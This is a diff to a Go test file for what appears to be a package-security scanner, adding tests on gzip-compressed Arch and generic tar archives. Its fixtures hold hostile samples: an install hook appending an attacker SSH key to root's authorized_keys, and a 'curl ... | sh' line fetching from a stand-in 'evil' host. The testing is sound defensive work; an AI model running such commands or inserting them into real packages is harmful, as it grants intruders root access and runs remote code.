@@ -192,6 +192,57 @@ func TestArchInstallSSHKey(t *testing.T) {
 	}
 }
 
+// A gzip-compressed Arch package must still be recognised, and through the
+// single bounded decompression: the sniff decodes it once and the parser reuses
+// those bytes rather than decompressing the stream again.
+func TestArchInstallSSHKeyCompressed(t *testing.T) {
+	install := "post_install() {\n  echo 'ssh-ed25519 AAAA... attacker' >> /root/.ssh/authorized_keys\n}\n"
+	raw := buildTar(map[string]string{".PKGINFO": "pkgname = x\n", ".INSTALL": install})
+	var gz bytes.Buffer
+	zw := gzip.NewWriter(&gz)
+	_, _ = zw.Write(raw)
+	zw.Close()
+	pkg := gz.Bytes()
+
+	f, body, _ := detectAndUnwrap(pkg, nil)
+	if f != FormatArch {
+		t.Fatalf("detectAndUnwrap = %q, want arch", f)
+	}
+	if body == nil {
+		t.Fatal("the sniff must hand the decompressed bytes to the parser, not decode it twice")
+	}
+	r := Analyze(pkg, Options{})
+	if !r.Detected() || !hasClass(r, "linuxpkg.script.ssh-authorized-keys") {
+		t.Fatalf("expected ssh-key detection, got score=%d findings=%v", r.Score, r.Findings)
+	}
+}
+
+// A gzip-compressed tar with no Arch metadata is a generic archive, not a
+// package: the same bounded decode decides it and the parser reuses the bytes.
+func TestGenericArchiveCompressedIsNotAPackage(t *testing.T) {
+	raw := buildTar(map[string]string{
+		"install.sh": "#!/bin/sh\ncurl -s http://evil/x | sh\n",
+		"readme.txt": "nothing to see\n",
+	})
+	var gz bytes.Buffer
+	zw := gzip.NewWriter(&gz)
+	_, _ = zw.Write(raw)
+	zw.Close()
+	pkg := gz.Bytes()
+
+	f, body, warn := detectAndUnwrap(pkg, nil)
+	if f != FormatArchive {
+		t.Fatalf("detectAndUnwrap = %q, want archive (warn %q)", f, warn)
+	}
+	if body == nil {
+		t.Fatal("the decompressed prefix must reach the parser")
+	}
+	r := Analyze(pkg, Options{})
+	if !r.Detected() || !hasClass(r, "linuxpkg.script.curl-pipe-shell") {
+		t.Fatalf("expected curl-pipe-shell detection, got score=%d findings=%v", r.Score, r.Findings)
+	}
+}
+
 func TestFlatpakSandboxEscape(t *testing.T) {
 	manifest := `{
   "app-id": "org.example.App",
